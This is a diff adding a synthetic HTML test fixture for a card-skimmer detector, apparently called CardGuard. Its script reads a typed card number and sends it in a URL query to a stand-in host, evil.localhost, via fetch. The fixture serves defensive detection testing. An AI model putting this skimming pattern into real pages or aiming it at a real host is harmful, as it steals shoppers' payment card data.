@@ -1,0 +1,28 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rules B01/B16 (T01). Technique: typed card
+     value exfiltrated as a URL query parameter via fetch. Blast radius: none;
+     the destination is the local sink. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T01 query-param fetch</title></head>
+  <body>
+    <form>
+      <label for="card">Card number</label>
+      <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+      <button id="go" type="button">Run</button>
+    </form>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", async () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        await fetch(`http://evil.localhost:8080/t01?cc=${encodeURIComponent(pan)}`, {
+          mode: "no-cors",
+          headers: { "x-cardguard-channel": "t01" },
+        });
+        window.__cgSettled = { started };
+      });
+    </script>
+  </body>
+</html>
